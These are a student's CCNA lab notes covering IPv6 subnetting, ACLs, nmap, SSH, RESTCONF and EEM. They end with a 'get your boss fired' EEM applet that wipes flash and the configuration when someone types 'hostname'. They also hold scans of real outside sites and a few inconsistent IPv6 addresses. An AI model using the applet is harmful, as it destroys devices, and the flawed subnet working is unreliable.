@@ -1,0 +1,858 @@
+CCNA DAY 4 Notes Leo
+
+WARM UP 
+Configure the following:
+- CoreTAAS (10.41.1.2)
+- CoreBABA (10.41.1.4)
+- CUCM (10.41.100.8)
+
+
+=====================
+
+IPV6
+
+Exercise 1 : Subnet for 8 offices using the network address fd00:1::/64
+
+C: 8 Offices = 3 bits
+A: /64 + 3 bits = 67 (5 Butas, 1st Hex, 2i)
+I: fd00:0001:0000:0000:0000:0000:0000:0000/67
+	1st Office    :0000:
+	2nd Office    :2000:
+	3rd Office    :4000:
+	4th Office    :6000:
+		~to 8th Office
+
+==========
+Ex:1.1
+Subnet for 4 office using the network addess fd00:2::/88
+
+C: 4 office : 2 bits
+A: /88 + 2 bits = /90  (6th, 3rd Hex, 4i) 
+I: fd00:0002:0000:0000:0000:0000:0000:0000/90
+	1st:		   :0000:
+	2nd:		   :0040:
+	3rd:		   :0080:
+	4th:		   :00C0:
+=
+Ex: 2
+2.1
+Using the 3rd office:
+Network: fd00:0002:0000:0000:0000:0080:0000:0000 /90
+
+Apply the 1st Valid IP on R1
+Apply the Last Valid IP on R2
+
+FIRST VALID: fd00:0002:0000:0000:0000:0080:0000:0001 /90
+LAST VALID: fd00:0002:0000:0000:0000:00B0:FFFF:FFFF /90
+NOT NETWORK: fd00:0002:0000:0000:0000:00C0:0000:0000 /90
+
+=====
+2.2
+Using the 3rd office:
+Network: fd00:0002:0000:0000:0000:0080:0000:0000 /90
+
+Apply the 1st Valid IP on R1 on I4
+Apply the Last Valid IP on R2 on R4
+
+FIRST VALID: fd00:0002:0000:0000:0000:0080:0000:0001 /90
+		fd00:2::80:0:1/90
+LAST VALID: fd00:0002:0000:0000:0000:00B0:FFFF:FFFF /90
+		fd00:2::BF:FFFF:FFFF/90
+NOT NETWORK: fd00:0002:0000:0000:0000:00C0:0000:0000 /90
+
+==
+2.3
+!@I4 - Google DNS
+conf t
+ipv6 unicast-routing
+int e0/0
+no shut
+ipv6 add fd00:2::80:0:1/90
+end
+
+!@R4
+conf t
+ipv6 unicast-routing
+int e0/0
+no shut
+ipv6 add fd00:2::BF:FFFF:FFFF/90
+end
+ping fd00:2::80:0:1      >>>> should be pingable.
+
+==============
+Example exercise 3:
+
+Subnet for 52 offices using the network address fd00:3:0:33::/112. Determine the 6th subnets.
+
+fd00:3:0:33::/112.
+C: 52 = 6 bits
+A: /112 + 6bits = /118 ( 8th, 2nd Hex , 4i)
+I: fd00:0003:0000:00033:0000:0000:0000:0000 /118
+1st fd00:0003:0000:00033:0000:0000:0000:0000 /118
+2nd fd00:0003:0000:00033:0000:0000:0000:0400 /118 >>> (4i)increment by 4
+3rd fd00:0003:0000:00033:0000:0000:0000:0800 /118
+4th fd00:0003:0000:00033:0000:0000:0000:0C00 /118
+5th fd00:0003:0000:00033:0000:0000:0000:1000 /118
+6th fd00:0003:0000:00033:0000:0000:0000:1400 /118
+
+The next network: fd00:0003:0000:00033:0000:0000:0000:1800 /118  >>>> (NOT NETWORK)
+
+Network	: fd00:0003:0000:00033:0000:0000:0000:1400 /118
+1st 	: fd00:0003:0000:00033:0000:0000:0000:1401 /118   | fd00:3:0:33::1401/118
+Last	: fd00:0003:0000:00033:0000:0000:0000:17FF /118   | fd00:3:0:33::17FF/118
+
+Not	: fd00:0003:0000:00033:0000:0000:0000:1800 /118
+====
+Config:
+
+!@R4 e0/1 - Apply 1st IP to R4 e0/1
+conf t
+ipv6 unicast-routing
+int e0/1
+no shut
+ipv6 add fd00:3:0:33::1401/118
+end
+
+Check:
+ping fd00:3:0:33::17FF
+Type escape sequence to abort.
+Sending 5, 100-byte ICMP Echos to FD00:3:0:33::17FF, timeout is 2 seconds:
+!!!!!
+Success rate is 100 percent (5/5), round-trip min/avg/max = 1/1/1 ms
+
+===
+!@P1 e0/1 - Apply LAST IP to P1 e0/1
+conf t
+ipv6 unicast-routing
+int e0/1
+no shut
+ipv6 add fd00:3:0:33::17FF/118
+end
+
+Check:
+P1#ping fd00:3:0:33::1401
+Type escape sequence to abort.
+Sending 5, 100-byte ICMP Echos to FD00:3:0:33::1401, timeout is 2 seconds:
+!!!!!
+Success rate is 100 percent (5/5), round-trip min/avg/max = 1/3/15 ms
+
+====================
+UNICAST ROUTING : One to One traffic
+MULTICAST: One to Many
+BROADCAST: To All
+
+ANYCAST: One to the nearest
+>>> All IPV6 have anycast range.
+
+LAST ANYCAST ADDRESS - from /120 and below   Last 128 IPs
+
+++
+ANYCAST Sample
+
+The next network: fd00:0003:0000:00033:0000:0000:0000:1800 /118  >>>> (NOT NETWORK)
+
+Network	: fd00:0003:0000:00033:0000:0000:0000:1400 /118
+1st 	: fd00:0003:0000:00033:0000:0000:0000:1401 /118   | fd00:3:0:33::1401/118
+
+NON ANYCAST: fd00:0003:0000:00033:0000:0000:0000:177F
+1st ANYCAST: fd00:0003:0000:00033:0000:0000:0000:1780    >>> HEX 80
+
+Last	: fd00:0003:0000:00033:0000:0000:0000:17FF /118   | fd00:3:0:33::17FF/118
+
+Not	: fd00:0003:0000:00033:0000:0000:0000:1800 /118
+
+====================
+
+EXERCISE 4: Subnet for 182 offices using the network address fd00:4::/100
+Determine the 3rd subnet.
+
+C: 182 = 8 bits
+A: /100 + 8 bits = /108 ( 7th, 3rd Hex , 1i)
+I: fd00:4::/108 | fd00:0004:0000:0000:0000:0000:0000:0000/108
+ fd00:0004:0000:0000:0000:0000:0000:0000/108  |  fd00:4::/108
+1st: fd00:0004:0000:0000:0000:0000:0000:0000/108
+2nd: fd00:0004:0000:0000:0000:0000:0010:0000/108
+3rd: fd00:0004:0000:0000:0000:0000:0020:0000/108
+
+NOT NETWORK: fd00:0004:0000:0000:0000:0000:0030:0000/108
+
+ANY NETWORK: fd00:0004:0000:0000:0000:0000:0020:0000/108
+1st VALID: fd00:0004:0000:0000:0000:0000:0020:0001/108
+
+NON ANY: fd00:0004:0000:0000:0000:0000:002F:FF7F/108
+FIRST ANY: fd00:0004:0000:0000:0000:0000:002F:FF80/108  >>> Constant 80 value
+LAST ANY: fd00:0004:0000:0000:0000:0000:002F:FFFF/108
+
++++++++++++++
+
+!@cmd
+cd desktop
+cd (Foldername)
+git clone -b ccna https://github.com/4rthurcyber08/rivan_day4
+
+git clone -b ccna https://github.com/4rthurcyber08/sshautomate
+
+=============
+
+##### OSI LAYER ####
+
+1ST. 
+PHYSICAL LAYER - measured in Bits and Bytes (b)
+
+		Bytes - data
+		Bits - physical transmission (speed)
+
+Voltage  - Poe standard = 802.3af,at,bt
+Interface - UTP Cable, Fiber,Radio Frequency
+Transmission - 
+	- Full Duplex - WIRED
+	- Half Duplex - Wireless (WIFI) - divided to all connected devices
+
+--VOLTAGE Check--
+1.1 Command line in sw.
+sh power inline
+
+Available:124.0(w)  Used:58.9(w)  Remaining:65.1(w)
+
+Interface Admin  Oper       Power   Device              Class Max
+                            (Watts)                            
+--------- ------ ---------- ------- ------------------- ----- ----
+Fa0/1     auto   off        0.0     n/a                 n/a   15.4 
+Fa0/2     auto   on         8.3     AIR-AP1815I-A-K9    0     15.4 
+Fa0/3     auto   off        0.0     n/a                 n/a   15.4 
+Fa0/4     auto   on         15.4    AIR-SAP2702E-B-K9   4     15.4 
+Fa0/5     auto   on         6.4     IP Phone 8945       2     15.4 
+Fa0/6     auto   on         7.0     Ieee PD             2     15.4 
+Fa0/7     auto   on         6.4     IP Phone 8945       2     15.4 
+Fa0/8     auto   on         15.4    Ieee PD             3     15.4 
+Fa0/9     auto   off        0.0     n/a                 n/a   15.4 
+Fa0/10    auto   off        0.0     n/a                 n/a   15.4 
+Fa0/11    auto   off        0.0     n/a                 n/a   15.4 
+Fa0/12    auto   off        0.0     n/a                 n/a   15.4 
+------
+1.2. MODE Button in Core Swith - select POE
+
+=====
+
+2ND.
+ DATA LINK LAYER  - Ethernet Frame
+
+Preamble - use to convert to Binary 
+FCS - Frame check sequence
+
+Fail in FCS may lead to CRC errors - caused might be defective cables
+check
+COREbaba-41#sh int fa0/1 
+FastEthernet0/1 is up, line protocol is up (connected) 
+  Hardware is Fast Ethernet, address is f025.72e9.2f81 (bia f025.72e9.2f81)
+  MTU 1500 bytes, BW 100000 Kbit/sec, DLY 100 usec, 
+     reliability 255/255, txload 1/255, rxload 1/255
+  Encapsulation ARPA, loopback not set
+  Keepalive set (10 sec)
+  Full-duplex, 100Mb/s, media type is 10/100BaseTX
+  input flow-control is off, output flow-control is unsupported 
+  ARP type: ARPA, ARP Timeout 04:00:00
+  Last input never, output 00:00:01, output hang never
+  Last clearing of "show interface" counters never
+  Input queue: 0/75/0/0 (size/max/drops/flushes); Total output drops: 0
+  Queueing strategy: fifo
+  Output queue: 0/40 (size/max)
+  5 minute input rate 0 bits/sec, 0 packets/sec
+  5 minute output rate 0 bits/sec, 0 packets/sec
+
+---
+ 0 runts, 0 giants, 0 throttles
+
+giants - data is big (bigger than MTU size)
+to check:
+good:
+ping -l 1200 10.12.1.4
+Pinging 10.12.1.4 with 1200 bytes of data:
+Reply from 10.12.1.4: bytes=1200 time=3ms TTL=252
+Reply from 10.12.1.4: bytes=1200 time=2ms TTL=252
+Reply from 10.12.1.4: bytes=1200 time=4ms TTL=252
+Reply from 10.12.1.4: bytes=1200 time=3ms TTL=252
+Ping statistics for 10.12.1.4:
+    Packets: Sent = 4, Received = 4, Lost = 0 (0% loss),
+Approximate round trip times in milli-seconds:
+    Minimum = 2ms, Maximum = 4ms, Average = 3ms
+
+
+C:\Users\Administrator\Desktop\leo>ping -l 1600 10.12.1.4
+
+Pinging 10.12.1.4 with 1600 bytes of data:
+Reply from 10.12.1.4: bytes=1600 time=4ms TTL=252
+Reply from 10.12.1.4: bytes=1600 time=3ms TTL=252
+Reply from 10.12.1.4: bytes=1600 time=3ms TTL=252
+Reply from 10.12.1.4: bytes=1600 time=3ms TTL=252
+
+Ping statistics for 10.12.1.4:
+    Packets: Sent = 4, Received = 4, Lost = 0 (0% loss),
+Approximate round trip times in milli-seconds:
+    Minimum = 3ms, Maximum = 4ms, Average = 3ms
+
+fragment  -f
+C:\Users\Administrator\Desktop\leo>ping -f -l 1600 10.12.1.4
+Pinging 10.12.1.4 with 1600 bytes of data:
+Packet needs to be fragmented but DF set.
+Packet needs to be fragmented but DF set.
+Packet needs to be fragmented but DF set.
+Packet needs to be fragmented but DF set.
+
+Ping statistics for 10.12.1.4:
+    Packets: Sent = 4, Received = 0, Lost = 4 (100% loss),
+
+ping -f -l 1500 10.12.1.4  >>>> still not 
+Pinging 10.12.1.4 with 1500 bytes of data:
+Packet needs to be fragmented but DF set.
+Packet needs to be fragmented but DF set.
+Packet needs to be fragmented but DF set.
+
+Ping statistics for 10.12.1.4:
+    Packets: Sent = 3, Received = 0, Lost = 3 (100% loss),
+
+----------
+runts - data enters but not read
+
+-->nmap -sP 10.3.3.0/24  >>> check all connected IP to the device
+====
+
+3rd 
+NETWORK LAYER - Source and Destination 
+
+arp -a = to view the IP-to-MAC address mappings currently stored in your device's Address Resolution Protocol (ARP) 
+
+
+====
+4TH
+TRANSPORT LAYER
+SEGMENT - TCP & UDP
+
+TCP - anything relies on stable connection.
+RTP - connection (voice)  - packets - connection (voice)
+
+SOURCE PORT
+DEST. PORT
+
+!@cmd 
+to check other connect
+netstat -n -p tcp  >> to check connected established session to your computer.
+
+netstat -n -p tcp | findstr 10.M.1.10 (office pc)
+
+PS C:\Users\Administrator> netstat -n -p tcp | findstr 445
+  TCP    10.41.1.10:55726       10.82.1.10:445         ESTABLISHED
+PS C:\Users\Administrator> net use \\10.31.1.10\ipc$
+
+net use \\10.k.1.10\ipc$
+netuse x: /delete - delete connection
+
+x - directory change every connec
+
+net use x: \\10.k1.10\c$  >>> other pc
+x:
+
+dir /ah
+
+
+!@cmd
+nmap -v 10.m.1.10  (pc,camera etc) >> to check open ports in PC
+
+=======
+Port : 69,2000,5000  
+>>> this ports should be open to access
+
+!@CoreBABA
+conf t
+monitor session 1 source interface fa0/3,fa0/5,fa0/7
+monitor session 1 destination interface fa0/1,fa0/9
+end
+
+
+====================
+5. SESSION LAYER
+- RTP - packets - connection (voice)
+RTP Steams
+
+====================
+6. PRESENTATION LAYER
+Voice is Analog to transform this you need codec
+codec g711 g729
+
+====================
+7 APPLICATION LAYER
+RTP player - This can be view using Wireshark application.
+
+
+==
+Terms
+Encaplusation - pagbuo
+Deencapsulation - gather data
+==============
+D: VMs > csr100 Ova
+rename: 
+
+UTM-PH > Small > Import
+
+UTM-JP > Import
+
+
+Edit > Virtual Network Adaptor
+ subnet ip 192.168.102.0 Subnet Mask: 255.255.255.0
+
+VMNET 1
+VMNET 2
+VMNET 3
+VMNET 4
+VMNET 8
+VMNET 15
+VMNET 16
+VMNET 17
+
+!@cmd
+192.168.102.11 PH 
+192.168.102.12 JP
+
+TELNET
+admin
+pass
+
+Give Internet to VMs
+
+!@!UTM-PH,JP
+conf t
+ip domain lookup
+ip name-server 8.8.8.8
+ip route 0.0.0.0 0.0.0.0 208.8.8.2
+end
+ping 8.8.8.8
+
+====
+BLOCK SITES
+
+Porn Sites IP: To Block
+Pornhub - 	66.254.114.41
+Redtube - 	66.254.114.238
+Faketaxi - 	66.254.114.234
+Bangbros - 	66.254.114.234
+Pinayflix - 	104.21.55.88
+Xhamster - 	104.16.3.81
+Iyottube - 	208.77.20.35
+Chaturbate -	104.19.161.95
+Sulasok - 	172.67.159.23
+
+!@UTM-PH - Blocking Config
+config t
+ no ip access-list standard FWP1
+ ip access-list standard FWP1
+  deny __.__.__.__  __.__.__.__
+  deny __.__.__.__  __.__.__.__
+  deny __.__.__.__  __.__.__.__
+  permit any
+ int gi 1
+  ip access-group FWP1 in
+  end
+show ip access-list int g1
+
+!@UTM-PH - sample
+config t
+ no ip access-list standard NOPORN
+ ip access-list standard NOPORN
+  deny 66.254.114.0  0.0.0.255
+  deny 104.0.0.0  0.255.255.255
+  deny 172.67.159.23  0.0.0.0
+  deny host 208.77.20.35
+  permit any
+ int gi 1
+  ip access-group NOPORN in
+  end
+show ip access-list int g1
+
+UTM-PH#show ip access-list int g1
+Standard IP access list NOPORN in
+    30 deny   172.67.159.23
+    40 deny   208.77.20.35
+    10 deny   66.254.114.0, wildcard bits 0.0.0.255
+    20 deny   104.0.0.0, wildcard bits 0.255.255.255
+    50 permit any
+
+
+= Removing Block of porn
+config t
+ int gi 1
+  no ip access-group NOPORN in
+  end
+
+==================
+Sample: 
+BLOCK Schools - Create Firewall Policy Mons
+to block the ff:
+
+ping www.dlsu.edu.ph - 172.66.161.211
+ping www.ccp.edu.ph - 50.6.160.47
+ping www.ue.edu.ph - 155.137.92.102
+ping www.feu.edu.ph - 184.168.125.216
+
+!@UTMPH
+
+
+config t
+ no ip access-list standard NOSCHOOL
+ ip access-list standard NOSCHOOL
+  deny 172.66.161.211 0.0.0.0
+  deny 50.6.160.47 0.0.0.0
+  deny 155.137.92.102 0.0.0.0
+  deny 184.168.125.216 0.0.0.0
+  permit any
+ int gi 1
+  ip access-group NOSCHOOL in
+  end
+show ip access-list int g1
+
+
+
+= Removing Block of School sites
+config t
+ int gi 1
+  no ip access-group NOSCHOOL in
+  end
+
+
+--
+
+Standard IP access list FWP1 in
+    30 deny   155.137.92.102
+    10 deny   172.66.161.211
+    40 deny   184.168.125.216
+    20 deny   50.6.160.47
+    50 permit any
+
+nslookup -type=www www.dlsu.edu.ph 8.8.8.8
+
+===
+To view open ports:
+
+
+nmap -v www.neu.edu.ph
+nmap -v www.sti.edu.ph
+nmap -v www.dpwh.gov.ph
+nmap -v www.lto.gov.ph
+
+
+======
+Create Gambling Sites : Bet100.com
+!@UTMPH
+config t
+ int g1
+  ip add 208.8.8.100 255.255.255.0 secondary
+  no shut
+  exit
+ ip host www.bet100.com 208.8.8.100
+ ip access-list extended NAT 
+  25 deny ip 208.8.8.0 0.0.0.255 208.8.8.0 0.0.0.255
+  exit
+ service finger
+ service tcp-small-servers
+ service udp-small-servers
+ ip dns server
+ ip http server
+ ip http secure-server
+ telephony-service
+  no auto-reg-ephone
+  max-ephones 5
+  max-dn 20
+  ip source-address 208.8.8.11 port 2000
+  exit
+ voice service voip
+  allow-connections h323 to sip
+          
+  allow-connections sip to h323
+  allow-connections sip to sip
+  supplementary-service h450.12
+ sip
+   bind control source-interface g1
+   bind media source-interface g1
+   registrar server expires max 600 min 60
+ voice register global
+  mode cme
+  source-address 208.8.8.11 port 5060
+  max-dn 12
+  max-pool 12
+  authenticate register
+  create profile sync syncinfo.xml
+  end
+
+Check via Nmap. : nmap -v www.bet100.com
+
+PORT     STATE SERVICE
+7/tcp    open  echo
+9/tcp    open  discard
+13/tcp   open  daytime
+19/tcp   open  chargen
+22/tcp   open  ssh
+23/tcp   open  telnet
+53/tcp   open  domain
+79/tcp   open  finger
+80/tcp   open  http
+443/tcp  open  https
+1720/tcp open  h323q931
+2000/tcp open  cisco-sccp
+5061/tcp open  sip-tls
+MAC Address: 00:0C:29:37:A8:E9 (VMware)
+
+
+!@UTMPH
+telnet www.bet100.com 19
+
+exit: ctrl + shift + 6 + x
+
+
+======
+
+### Protect you GAMBLING SITES
+Create an extended ACL named FWP4
+Open only the following ports:
+  http, https, ping, ssh, dns
+
+Ports opened:
+http: 80
+https: 443
+ping : icmp
+ssh : 22
+dns : 53
+
+Formula:
+|  PROTOCOL       |  HACKER  |  VICTIM  |  PORT         |
+| ---             | ---      | ---      | ---           |
+| TCP/UDP/ICMP/IP |   ANY    |          |  Dest.Port eq |
+
+
+Ports
+http: 80
+https: 443
+ping : icmp
+ssh : 22
+dns : 53
+~~~~~~
+
+!@UTM-PH
+conf t
+ no ip access-list extended FWP4
+ ip access-list extended FWP4
+ permit tcp Any host www.bet100.com eq 80 log
+ permit tcp Any host www.bet100.com eq 443 log
+ permit icmp Any host www.bet100.com log
+ permit tcp Any host www.bet100.com eq 22 log
+ permit tcp Any host www.bet100.com eq 53 log
+ Int gi 3
+   no ip access-group FWP4 in
+ Int gi 1
+   ip access-group FWP4 in
+  end
+
+!@CMD - To VERIFY
+nmap -v www.bet100.com
+
+------------------
+
+
+
+### Remember Ports
+Create an access-list named FWP6 to open the following ports:  
+www.bet100.com open only sccp, sip, imap, smtp, pop3, ftp, tftp, ntp
+
+SCCP 2000
+SIP 5060
+IMAP 143
+SMTP 587 
+POP3 110
+FTP  21 =  Control 21 / Active Data 20
+TFTP 69
+NTP 123
+
+~~~
+!@UTM-PH
+conf t
+ no ip access-list extended FWP6
+ ip access-list extended FWP6
+ permit tcp Any host www.bet100.com eq 2000 log
+ permit tcp Any host www.bet100.com eq 5060 log
+ permit tcp Any host www.bet100.com eq 143 log
+ permit tcp Any host www.bet100.com eq 25 log
+ permit tcp Any host www.bet100.com eq 110 log
+ permit tcp Any host www.bet100.com eq 21 log
+ permit udp Any host www.bet100.com eq 69 log
+ permit udp Any host www.bet100.com eq 123 log
+ Int gi 1
+  ip access-group FWP6 in
+  end
+
+UDP Scan 
+!@Cmd : nmap -sU --min-rate 2000 www.bet100.com 
+
+
+remove access
+!@UTM-PH
+Int gi 1
+  no ip access-group FWP6 in
+  end
+sh run | s int
+
+
+!@Cmd 
+telnet 10.m.1.2
+
+pass: SCHOOL
+pass: COURSE
+pass: pass
+
+
+
+
+
+HOW TO ESTABLISH SECURE CONNECTION
+
+- PUBLIC KEY
+
+!@UTM-PH
+conf t
+hostname CTAAS-SEC
+ip domain name ccna.sec
+crypto key generate rsa
+
+=
+Will asked How many BITS module: 2048
+=
+
+ip ssh version 2
+line vty 0 14
+login local
+transport input all
+username admin privilege 15 secret pass
+end
+~
+change setting CRT
+ssh2
+input IP
+port 22
+check username and enter the username.
+prio password in first in authentication
+~
+
+SSH th
+
+once connected CRT below has : ssh2:AES-256
+>> meaning encypted
+>> CRT has the public key that's why router is accessible
+
+
+===
+
+!@UTMPH
+
+Convert Cisco code to JSON Format
+
+RESTCONF
+- Protocol : https
+- Port: 443
+-Encoding : JSON/XML
+-HTTPS METHODS: GET PUT PATCH DELETE
+
+NETCONF - OLDER
+- Protocol : SSH
+- Port: 830
+-Encoding : XML
+
+__NETCONF Operations__
+  <get>           > retrieve configuration/state  
+  <get-config>    > retrieve a datastore  
+  <edit-config>   > push configuration  
+  <delete-config> > delete configuration  
+  <copy-config>   > copy datastore  
+
+#sh netconf-yang status
+
+
+!@UTMPH
+conf t
+ username admin priv 15 secret pass
+ ip http server
+ ip http secure-server
+ restconf
+ end
+
+
+!@cmd
+curl.exe -k -u admin:pass -H "Accept: application/yang-data+xml" https://192.168.102.11/restconf/data/ietf-interfaces:interfaces
+>>>> will view to xml format
+
+curl.exe -k -u admin:pass -H "Accept: application/yang-data+json" https://192.168.102.11/restconf/data/ietf-interfaces:interfaces
+>>>> to json
+
+
+
+conf t
+int loopback 1
+ip add 1.1.1.1 255.255.255.255
+
+
+==============
+
+DISTRIBUTED CONTROL PLANE in MERAKI
+
+MANAGEMENT PLANE - plan
+CONTROL PLANE - thinking >> sdn controller
+DATA PLANE - action
+
+SDN CONTROLLER
+Sdn App
+- Restconf
+- Netconf
+
+
+HYPERVISOR in Cisco
+
+EEM - Event Embeded Manager
+>>cisco will fix the logs >> notify the user BAWAL SHUTDOWN
+
+
+
+config t
+no event manager applet WatchLo0
+event manager applet WatchLo0
+  event syslog pattern "Interface Loopback0.* down" period 1
+  action 2.0 cli command "enable"
+  action 2.1 cli command "config t"
+  action 2.2 cli command "interface lo0"
+  action 2.3 cli command "no shutdown"
+  action 3.0 syslog msg "BAWAL SHUTDOWN, Loopback0 was brought up via EEM"
+  end
+event manager run WatchLo0
+
+
+UTM-PH#terminal monitor
+UTM-PH#
+*Nov 26 17:03:20.206: %LINEPROTO-5-UPDOWN: Line protocol on Interface Loopback0, changed state to down
+*Nov 26 17:03:20.209: %LINK-5-CHANGED: Interface Loopback0, changed state to administratively down
+*Nov 26 17:03:20.936: %HA_EM-6-LOG: WatchLo0: BAWAL SHUTDOWN, Loopback0 was brought up via EEM
+*Nov 26 17:03:20.936: %HA_EM-6-LOG: WatchLo0: BAWAL SHUTDOWN, Loopback0 was brought up via EEM
+*Nov 26 17:03:22.874: %LINEPROTO-5-UPDOWN: Line protocol on Interface Loopback0, changed state to up
+*Nov 26 17:03:22.874: %LINK-3-UPDOWN: Interface Loopback0, changed state to up
+
+
+
+### 5. How to get your boss fired
+~~~
+!@UTM-PH-#$34T#
+config t
+no event manager applet byebye
+event manager applet byebye
+  event cli pattern "hostname" sync no skip yes
+  action 1.0 cli command "delete /force /recursive flash:"
+  action 1.1 cli command "delete /force /recursive bootflash:"
+  action 1.2 cli command "erase startup-config"
+  action 2.0 syslog msg "Deleting flash and rebooting the device.. BYE BYE"
+  action 3.0 reload
+  end
+event manager run byebye
+~~~
